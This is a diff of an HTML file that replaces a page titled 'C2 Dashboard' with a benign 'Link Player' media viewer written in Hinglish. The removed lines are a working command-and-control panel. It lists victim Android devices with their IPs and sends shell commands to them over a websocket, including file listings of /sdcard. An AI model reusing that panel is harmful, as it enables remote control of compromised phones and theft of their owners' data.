@@ -1,132 +1,441 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<title>C2 Dashboard</title>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Link Player — koi bhi URL, seedha play</title>
 <style>
-  * { margin:0; padding:0; box-sizing:border-box; }
-  body { background:#0a0a0a; color:#e0e0e0; font-family:monospace; display:flex; height:100vh; }
-  #sidebar { width:260px; background:#111; border-right:1px solid #222; overflow-y:auto; }
-  #sidebar h2 { padding:1rem; font-size:.85rem; color:#555; border-bottom:1px solid #1a1a1a; }
-  .victim {
-    padding:.75rem 1rem; cursor:pointer; border-bottom:1px solid #1a1a1a;
-    font-size:.8rem; transition:background .15s;
+  :root{
+    --bg:#0a0b10; --panel:#12141c; --line:#232734; --txt:#e8eaf2; --dim:#8a90a6;
+    --acc:#7c5cff; --acc2:#22d3ee; --ok:#22c55e; --warn:#f59e0b; --err:#ef4444;
   }
-  .victim:hover, .victim.active { background:#1a1a1a; }
-  .victim .vid   { color:#0f0; font-weight:700; }
-  .victim .meta  { color:#555; font-size:.7rem; margin-top:.2rem; }
-  #main { flex:1; display:flex; flex-direction:column; }
-  #log  { flex:1; overflow-y:auto; padding:1rem; font-size:.8rem; line-height:1.6; }
-  .entry.recv { color:#0f0; }
-  .entry.sent { color:#88f; }
-  .entry.sys  { color:#555; }
-  #controls { display:flex; gap:.5rem; padding:.75rem 1rem; border-top:1px solid #222; background:#111; }
-  #cmd { flex:1; background:#1a1a1a; border:1px solid #333; color:#e0e0e0;
-         padding:.5rem .75rem; border-radius:4px; font-family:monospace; font-size:.85rem; }
-  button {
-    background:#222; border:1px solid #333; color:#e0e0e0;
-    padding:.5rem 1rem; border-radius:4px; cursor:pointer; font-size:.8rem;
+  *{box-sizing:border-box}
+  html,body{margin:0;height:100%}
+  body{
+    background:radial-gradient(1200px 600px at 15% -10%, #1a1636 0%, transparent 60%),
+               radial-gradient(900px 500px at 100% 0%, #0e2b33 0%, transparent 55%), var(--bg);
+    color:var(--txt); font:15px/1.5 ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;
+    padding:22px; display:flex; flex-direction:column; align-items:center;
   }
-  button:hover { background:#333; }
-  #status { padding:.5rem 1rem; font-size:.7rem; color:#555;
-            border-bottom:1px solid #1a1a1a; background:#111; }
+  .wrap{width:100%; max-width:1000px}
+  header{display:flex; align-items:center; gap:12px; margin-bottom:16px; flex-wrap:wrap}
+  .logo{
+    width:38px;height:38px;border-radius:11px; flex:0 0 auto;
+    background:linear-gradient(135deg,var(--acc),var(--acc2));
+    display:grid;place-items:center;color:#0a0b10;font-weight:900;font-size:18px;
+  }
+  h1{font-size:19px;margin:0;letter-spacing:-.3px}
+  h1 span{color:var(--dim);font-weight:500;font-size:13px;display:block;letter-spacing:0}
+  .bar{display:flex;gap:9px;flex-wrap:wrap}
+  input[type=url]{
+    flex:1 1 320px; min-width:0; padding:14px 15px; border-radius:12px;
+    background:var(--panel); border:1px solid var(--line); color:var(--txt);
+    font-size:15px; outline:none; transition:border-color .15s, box-shadow .15s;
+  }
+  input[type=url]:focus{border-color:var(--acc); box-shadow:0 0 0 3px #7c5cff2e}
+  button{
+    padding:14px 20px; border-radius:12px; border:1px solid var(--line);
+    background:var(--panel); color:var(--txt); font-size:14px; font-weight:600;
+    cursor:pointer; transition:.15s;
+  }
+  button:hover{border-color:var(--acc); color:#fff}
+  button.primary{background:linear-gradient(135deg,var(--acc),#5b3df5); border-color:transparent; color:#fff}
+  button.primary:hover{filter:brightness(1.12)}
+  .tools{display:flex; gap:8px; flex-wrap:wrap; margin-top:10px; align-items:center}
+  .badge{
+    font-size:11px; font-weight:800; letter-spacing:.7px; text-transform:uppercase;
+    padding:5px 10px; border-radius:99px; border:1px solid var(--line); color:var(--dim);
+    background:#0e1017; display:none;
+  }
+  .badge.on{display:inline-block}
+  .badge.video,.badge.hls,.badge.dash{color:var(--ok); border-color:#22c55e55}
+  .badge.embed{color:var(--warn); border-color:#f59e0b55}
+  .badge.image{color:var(--acc2); border-color:#22d3ee55}
+  .title{font-size:15px; font-weight:600; margin:14px 2px 0; color:#fff; display:none}
+  .title.on{display:block}
+  .stage{
+    margin-top:12px; border-radius:16px; overflow:hidden; background:#05060a;
+    border:1px solid var(--line); min-height:120px; display:grid; place-items:center;
+  }
+  .stage video,.stage iframe,.stage img,.stage audio{width:100%; display:block; border:0}
+  .stage video{max-height:72vh; background:#000}
+  .stage img{max-height:78vh; object-fit:contain; margin:auto}
+  .stage audio{padding:26px}
+  .stage iframe{height:min(72vh,600px)}
+  .stage .pdf{height:min(80vh,760px)}
+  .empty{color:var(--dim); text-align:center; padding:52px 22px; font-size:14px}
+  .empty b{color:var(--txt)}
+  .note{margin-top:12px; font-size:13px; color:var(--dim); display:none; line-height:1.6}
+  .note.on{display:block}
+  .note b{color:var(--warn)}
+  .actions{display:flex; gap:8px; flex-wrap:wrap; margin-top:12px}
+  .actions a, .actions button{
+    font-size:13px; padding:9px 14px; border-radius:10px; text-decoration:none;
+    border:1px solid var(--line); color:var(--txt); background:#0e1017; cursor:pointer;
+  }
+  .actions a:hover, .actions button:hover{border-color:var(--acc2); color:#fff}
+  .hist{margin-top:20px}
+  .hist h2{font-size:11px; letter-spacing:1px; text-transform:uppercase; color:var(--dim); margin:0 0 8px}
+  .chips{display:flex; gap:7px; flex-wrap:wrap}
+  .chip{
+    font-size:12px; padding:7px 11px; border-radius:99px; background:#0e1017;
+    border:1px solid var(--line); color:var(--dim); cursor:pointer; max-width:280px;
+    overflow:hidden; text-overflow:ellipsis; white-space:nowrap;
+  }
+  .chip:hover{color:#fff; border-color:var(--acc)}
+  .qsel{display:none; align-items:center; gap:7px; font-size:12px; color:var(--dim)}
+  .qsel.on{display:flex}
+  select{background:var(--panel); color:var(--txt); border:1px solid var(--line); border-radius:8px; padding:7px 9px; font-size:12px}
+  footer{margin-top:26px; font-size:11px; color:#5c6275; text-align:center; line-height:1.7}
 </style>
 </head>
 <body>
+<div class="wrap">
+  <header>
+    <div class="logo">▶</div>
+    <h1>Link Player <span>Video, audio, image, PDF, stream — koi bhi URL chipkao</span></h1>
+  </header>
 
-<div id="sidebar">
-  <h2>VICTIMS</h2>
-  <div id="victim-list"></div>
-</div>
-
-<div id="main">
-  <div id="status">not connected</div>
-  <div id="log"></div>
-  <div id="controls">
-    <input id="cmd" placeholder="command..." />
-    <button onclick="sendCmd()">Send</button>
-    <button onclick="quickCmd('shell getprop ro.product.model')">Info</button>
-    <button onclick="quickCmd('shell ls /sdcard/')">Files</button>
-    <button onclick="quickCmd('shell dumpsys battery')">Battery</button>
+  <div class="bar">
+    <input id="url" type="url" placeholder="https://... yahan URL paste karo (Enter dabao)" autocomplete="off" spellcheck="false">
+    <button class="primary" id="load">Load</button>
+    <button id="clear">Clear</button>
   </div>
+
+  <div class="tools">
+    <span class="badge" id="badge"></span>
+    <span class="qsel" id="qsel">
+      Quality
+      <select id="quality"><option value="-1">Auto</option></select>
+    </span>
+  </div>
+
+  <div class="title" id="title"></div>
+
+  <div class="stage" id="stage">
+    <div class="empty">Abhi kuch load nahi hua.<br><b>Upar koi bhi link daalo</b> — direct video file, HLS stream, YouTube, image, PDF, kuch bhi.</div>
+  </div>
+
+  <div class="note" id="note"></div>
+  <div class="actions" id="actions"></div>
+
+  <div class="hist" id="histWrap" style="display:none">
+    <h2>Recent</h2>
+    <div class="chips" id="hist"></div>
+  </div>
+
+  <footer>
+    Direct files aur streams sabse best chalte hain. Kuch sites apna page embed hone nahi deti — unke liye "Open in new tab" use karo.
+  </footer>
 </div>
 
+<script src="https://cdn.jsdelivr.net/npm/hls.js@1.5.17/dist/hls.min.js"></script>
+<script src="https://cdn.dashjs.org/latest/dash.all.min.js"></script>
 <script>
-let ws, activeVid = null;
+(() => {
+  const $ = id => document.getElementById(id);
+  const stage = $('stage'), input = $('url'), badge = $('badge'), note = $('note'),
+        actions = $('actions'), titleEl = $('title'), qsel = $('qsel'), quality = $('quality');
+  const HKEY = 'lp_hist_v1';
+  let hls = null, dash = null;
 
-function connect() {
-  ws = new WebSocket(`ws://${location.host}/dashboard`);
+  const VID = ['mp4','webm','ogv','ogg','mov','m4v','mkv','avi','flv','3gp'];
+  const AUD = ['mp3','wav','m4a','aac','flac','opus','wma'];
+  const IMG = ['jpg','jpeg','png','gif','webp','avif','svg','bmp','ico'];
+  const EMBED_HOSTS = ['youtube.com','youtu.be','vimeo.com','dailymotion.com','dai.ly','facebook.com','fb.watch','twitch.tv','streamable.com','reddit.com','redgifs.com','tiktok.com','instagram.com','twitter.com','x.com','soundcloud.com','spotify.com','kick.com','rumble.com','bitchute.com','odysee.com','archive.org'];
 
-  ws.onopen = () => setStatus("connected");
-  ws.onclose = () => { setStatus("disconnected"); setTimeout(connect, 3000); };
+  function normalize(raw){
+    let s = (raw || '').trim();
+    if(!s) return '';
+    if(s.startsWith('//')) s = 'https:' + s;
+    else if(!/^[a-z][a-z0-9+.\-]*:\/\//i.test(s)) s = 'https://' + s;
+    return s;
+  }
 
-  ws.onmessage = e => {
-    const d = JSON.parse(e.data);
-    if (d.type === "victims") renderVictims(d.data);
-    if (d.type === "victim_join") addVictim(d.vid, d.info);
-    if (d.type === "victim_leave") removeVictim(d.vid);
-    if (d.type === "response" && d.vid === activeVid) appendLog(d.data, "recv");
-  };
-}
+  function ytId(u){
+    const h = u.hostname.replace(/^www\./,''), p = u.pathname;
+    if(h === 'youtu.be') return p.split('/')[1] || '';
+    if(p.startsWith('/shorts/')) return p.split('/')[2] || '';
+    if(p.startsWith('/embed/')) return p.split('/')[2] || '';
+    if(p.startsWith('/live/')) return p.split('/')[2] || '';
+    if(p.startsWith('/v/')) return p.split('/')[2] || '';
+    return u.searchParams.get('v') || '';
+  }
 
-function renderVictims(data) {
-  const list = document.getElementById("victim-list");
-  list.innerHTML = "";
-  for (const [vid, info] of Object.entries(data)) addVictim(vid, info);
-}
+  function classify(url){
+    let u;
+    try { u = new URL(url); } catch { return { kind: 'invalid' }; }
+    if(!/^https?:$/.test(u.protocol)) return { kind: 'invalid' };
+    const host = u.hostname.replace(/^www\./,'');
+    const path = u.pathname.toLowerCase();
+    const ext = (path.match(/\.([a-z0-9]{1,6})$/) || [,''])[1];
 
-function addVictim(vid, info) {
-  const el = document.createElement("div");
-  el.className = "victim";
-  el.id = `v-${vid}`;
-  el.innerHTML = `<div class="vid">${vid}</div>
-    <div class="meta">${info.model || "unknown"} | ${info.android || "?"} | ${info.ip || ""}</div>`;
-  el.onclick = () => selectVictim(vid);
-  document.getElementById("victim-list").appendChild(el);
-}
+    if(host.endsWith('youtube.com') || host === 'youtu.be'){
+      const id = ytId(u);
+      if(id) return { kind: 'youtube', id, start: u.searchParams.get('t') || '' };
+    }
+    if(host === 'vimeo.com' || host === 'player.vimeo.com'){
+      const m = u.pathname.match(/(\d{5,})/);
+      if(m) return { kind: 'vimeo', id: m[1] };
+    }
+    if(host === 'dailymotion.com' || host === 'dai.ly'){
+      const m = u.pathname.match(/([a-z0-9]{5,})/i);
+      if(m) return { kind: 'dm', id: m[1] };
+    }
+    if(host === 'soundcloud.com') return { kind: 'soundcloud', src: url };
+    if(ext === 'm3u8') return { kind: 'hls', src: url };
+    if(ext === 'mpd') return { kind: 'dash', src: url };
+    if(VID.includes(ext)) return { kind: 'video', src: url };
+    if(AUD.includes(ext)) return { kind: 'audio', src: url };
+    if(IMG.includes(ext)) return { kind: 'image', src: url };
+    if(ext === 'pdf') return { kind: 'pdf', src: url };
+    if(EMBED_HOSTS.some(h => host === h || host.endsWith('.' + h))) return { kind: 'embed', src: url };
+    return { kind: 'embed', src: url };
+  }
 
-function removeVictim(vid) {
-  document.getElementById(`v-${vid}`)?.remove();
-  if (activeVid === vid) appendLog(`[disconnected: ${vid}]`, "sys");
-}
+  function reset(){
+    if(hls){ hls.destroy(); hls = null; }
+    if(dash){ try{ dash.reset(); }catch(e){} dash = null; }
+    stage.innerHTML = '';
+    note.className = 'note'; note.textContent = '';
+    actions.innerHTML = '';
+    titleEl.className = 'title'; titleEl.textContent = '';
+    qsel.className = 'qsel';
+    quality.innerHTML = '<option value="-1">Auto</option>';
+    badge.className = 'badge';
+  }
 
-function selectVictim(vid) {
-  document.querySelectorAll(".victim").forEach(e => e.classList.remove("active"));
-  document.getElementById(`v-${vid}`)?.classList.add("active");
-  activeVid = vid;
-  appendLog(`[selected: ${vid}]`, "sys");
-}
+  function setBadge(kind){
+    const names = { video:'Video file', hls:'HLS stream', dash:'DASH stream', audio:'Audio',
+      image:'Image', pdf:'PDF', youtube:'YouTube', vimeo:'Vimeo', dm:'Dailymotion',
+      soundcloud:'SoundCloud', embed:'Web page', invalid:'Invalid' };
+    badge.textContent = names[kind] || kind;
+    badge.className = 'badge on ' + kind;
+  }
 
-function sendCmd() {
-  const cmd = document.getElementById("cmd").value.trim();
-  if (!cmd || !activeVid) return;
-  ws.send(JSON.stringify({ vid: activeVid, cmd }));
-  appendLog(`> ${cmd}`, "sent");
-  document.getElementById("cmd").value = "";
-}
+  function addAction(label, href, dl){
+    const a = document.createElement('a');
+    a.textContent = label; a.href = href; a.target = '_blank'; a.rel = 'noopener noreferrer';
+    if(dl) a.download = '';
+    actions.appendChild(a);
+  }
 
-function quickCmd(cmd) {
-  if (!activeVid) return;
-  ws.send(JSON.stringify({ vid: activeVid, cmd }));
-  appendLog(`> ${cmd}`, "sent");
-}
+  function copyBtn(text){
+    const b = document.createElement('button');
+    b.textContent = 'Copy direct link';
+    b.onclick = () => navigator.clipboard.writeText(text).then(
+      () => { b.textContent = 'Copied ✓'; setTimeout(() => b.textContent = 'Copy direct link', 1400); },
+      () => { b.textContent = 'Copy failed'; });
+    actions.appendChild(b);
+  }
 
-function appendLog(text, cls) {
-  const log = document.getElementById("log");
-  const el = document.createElement("div");
-  el.className = `entry ${cls}`;
-  el.textContent = text;
-  log.appendChild(el);
-  log.scrollTop = log.scrollHeight;
-}
+  function fallbackEmbed(url, why){
+    reset(); setBadge('embed');
+    const f = document.createElement('iframe');
+    f.src = url; f.allow = 'fullscreen; encrypted-media; picture-in-picture; autoplay';
+    f.referrerPolicy = 'no-referrer';
+    stage.appendChild(f);
+    note.className = 'note on';
+    note.innerHTML = '<b>' + why + '</b> Neeche "Open in new tab" se seedha khol lo agar player khali dikhe.';
+    addAction('Open in new tab ↗', url);
+    copyBtn(url);
+  }
 
-function setStatus(s) { document.getElementById("status").textContent = s; }
+  function makeVideo(src, kind){
+    const v = document.createElement('video');
+    v.controls = true; v.autoplay = true; v.playsInline = true; v.preload = 'metadata';
+    v.crossOrigin = 'anonymous';
+    stage.appendChild(v);
 
-document.getElementById("cmd").addEventListener("keydown", e => {
-  if (e.key === "Enter") sendCmd();
-});
+    if(kind === 'hls'){
+      if(window.Hls && Hls.isSupported()){
+        hls = new Hls({ enableWorker: true, lowLatencyMode: true, maxBufferLength: 40 });
+        hls.loadSource(src); hls.attachMedia(v);
+        hls.on(Hls.Events.MANIFEST_PARSED, (_, d) => {
+          if(d.levels.length > 1){
+            qsel.className = 'qsel on';
+            d.levels.forEach((lv, i) => {
+              const o = document.createElement('option');
+              o.value = i; o.textContent = lv.height ? lv.height + 'p' : Math.round(lv.bitrate/1000) + 'k';
+              quality.appendChild(o);
+            });
+          }
+          v.play().catch(() => {});
+        });
+        hls.on(Hls.Events.ERROR, (_, d) => {
+          if(d.fatal) fallbackEmbed(src, 'Stream play nahi hui.');
+        });
+      } else if(v.canPlayType('application/vnd.apple.mpegurl')){
+        v.src = src; v.play().catch(() => {});
+      } else {
+        fallbackEmbed(src, 'Is browser mein HLS support nahi hai.');
+        return;
+      }
+    } else if(kind === 'dash'){
+      if(window.dashjs){
+        dash = dashjs.MediaPlayer().create();
+        dash.initialize(v, src, true);
+      } else {
+        v.src = src;
+      }
+    } else {
+      v.src = src;
+    }
 
-connect();
+    v.addEventListener('error', () => {
+      if(kind === 'video') fallbackEmbed(src, 'Ye video file direct nahi chal rahi (shayad server block kar raha hai ya format support nahi).');
+    }, { once: true });
+  }
+
+  function render(url){
+    const c = classify(url);
+    reset();
+    setBadge(c.kind);
+
+    if(c.kind === 'invalid'){
+      stage.innerHTML = '<div class="empty">URL sahi nahi lag raha. Poora link do, jaise <b>https://site.com/video.mp4</b></div>';
+      badge.className = 'badge';
+      return;
+    }
+
+    if(c.kind === 'youtube'){
+      const st = /^\d+$/.test(c.start) ? '&start=' + c.start : '';
+      const f = document.createElement('iframe');
+      f.src = 'https://www.youtube-nocookie.com/embed/' + c.id + '?rel=0&modestbranding=1&playsinline=1&autoplay=1' + st;
+      f.allow = 'accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; fullscreen';
+      f.allowFullscreen = true; f.referrerPolicy = 'no-referrer';
+      stage.appendChild(f);
+      addAction('YouTube par kholo ↗', url); copyBtn(url);
+      fetch('https://www.youtube.com/oembed?format=json&url=' + encodeURIComponent(url))
+        .then(r => r.ok ? r.json() : null)
+        .then(j => { if(j && j.title){ titleEl.textContent = j.title; titleEl.className = 'title on'; } })
+        .catch(() => {});
+      return;
+    }
+
+    if(c.kind === 'vimeo'){
+      const f = document.createElement('iframe');
+      f.src = 'https://player.vimeo.com/video/' + c.id + '?autoplay=1';
+      f.allow = 'autoplay; fullscreen; picture-in-picture';
+      f.allowFullscreen = true; f.referrerPolicy = 'no-referrer';
+      stage.appendChild(f);
+      addAction('Vimeo par kholo ↗', url); copyBtn(url);
+      fetch('https://vimeo.com/api/oembed.json?url=' + encodeURIComponent(url))
+        .then(r => r.ok ? r.json() : null)
+        .then(j => { if(j && j.title){ titleEl.textContent = j.title; titleEl.className = 'title on'; } })
+        .catch(() => {});
+      return;
+    }
+
+    if(c.kind === 'dm'){
+      const f = document.createElement('iframe');
+      f.src = 'https://www.dailymotion.com/embed/video/' + c.id + '?autoplay=1';
+      f.allow = 'autoplay; fullscreen; picture-in-picture';
+      f.allowFullscreen = true; f.referrerPolicy = 'no-referrer';
+      stage.appendChild(f);
+      addAction('Dailymotion par kholo ↗', url); copyBtn(url);
+      return;
+    }
+
+    if(c.kind === 'soundcloud'){
+      const f = document.createElement('iframe');
+      f.src = 'https://w.soundcloud.com/player/?url=' + encodeURIComponent(url) + '&auto_play=true&visual=true';
+      f.allow = 'autoplay';
+      stage.appendChild(f);
+      addAction('SoundCloud par kholo ↗', url); copyBtn(url);
+      return;
+    }
+
+    if(c.kind === 'video' || c.kind === 'hls' || c.kind === 'dash'){
+      makeVideo(c.src, c.kind);
+      addAction('Naye tab mein kholo ↗', c.src);
+      addAction('Download', c.src, true);
+      copyBtn(c.src);
+      if(c.kind === 'video'){
+        const probe = document.createElement('video');
+        probe.src = c.src;
+      }
+      return;
+    }
+
+    if(c.kind === 'audio'){
+      const a = document.createElement('audio');
+      a.controls = true; a.autoplay = true; a.src = c.src;
+      stage.appendChild(a);
+      addAction('Naye tab mein kholo ↗', c.src); addAction('Download', c.src, true); copyBtn(c.src);
+      return;
+    }
+
+    if(c.kind === 'image'){
+      const i = document.createElement('img');
+      i.src = c.src; i.alt = 'preview';
+      i.onerror = () => fallbackEmbed(c.src, 'Image load nahi hui.');
+      stage.appendChild(i);
+      addAction('Full size ↗', c.src); addAction('Download', c.src, true); copyBtn(c.src);
+      return;
+    }
+
+    if(c.kind === 'pdf'){
+      const f = document.createElement('iframe');
+      f.className = 'pdf'; f.src = c.src; f.referrerPolicy = 'no-referrer';
+      stage.appendChild(f);
+      addAction('PDF kholo ↗', c.src); addAction('Download', c.src, true);
+      return;
+    }
+
+    const f = document.createElement('iframe');
+    f.src = c.src; f.allow = 'fullscreen; encrypted-media; picture-in-picture; autoplay';
+    f.referrerPolicy = 'no-referrer';
+    stage.appendChild(f);
+    note.className = 'note on';
+    note.innerHTML = '<b>Ye ek web page hai.</b> Kuch sites embed rok deti hain — khali dikhe to "Open in new tab" dabao.';
+    addAction('Open in new tab ↗', c.src); copyBtn(c.src);
+  }
+
+  function pushHistory(url){
+    let list = [];
+    try { list = JSON.parse(localStorage.getItem(HKEY) || '[]'); } catch(e){}
+    list = [url, ...list.filter(x => x !== url)].slice(0, 12);
+    localStorage.setItem(HKEY, JSON.stringify(list));
+    drawHistory();
+  }
+
+  function drawHistory(){
+    let list = [];
+    try { list = JSON.parse(localStorage.getItem(HKEY) || '[]'); } catch(e){}
+    const box = $('hist'), wrap = $('histWrap');
+    box.innerHTML = '';
+    if(!list.length){ wrap.style.display = 'none'; return; }
+    wrap.style.display = 'block';
+    list.forEach(u => {
+      const c = document.createElement('div');
+      c.className = 'chip'; c.textContent = u; c.title = u;
+      c.onclick = () => { input.value = u; go(); };
+      box.appendChild(c);
+    });
+  }
+
+  function go(){
+    const url = normalize(input.value);
+    if(!url) return;
+    input.value = url;
+    render(url);
+    pushHistory(url);
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  }
+
+  $('load').onclick = go;
+  $('clear').onclick = () => { input.value = ''; reset(); badge.className = 'badge'; input.focus(); };
+  input.addEventListener('keydown', e => { if(e.key === 'Enter') go(); });
+  input.addEventListener('paste', () => setTimeout(() => { if(input.value.trim().length > 6) go(); }, 60));
+  quality.addEventListener('change', () => {
+    if(hls) hls.currentLevel = parseInt(quality.value, 10);
+  });
+  window.addEventListener('keydown', e => { if(e.key === 'Escape') $('clear').click(); });
+
+  drawHistory();
+  input.focus();
+})();
 </script>
 </body>
 </html>
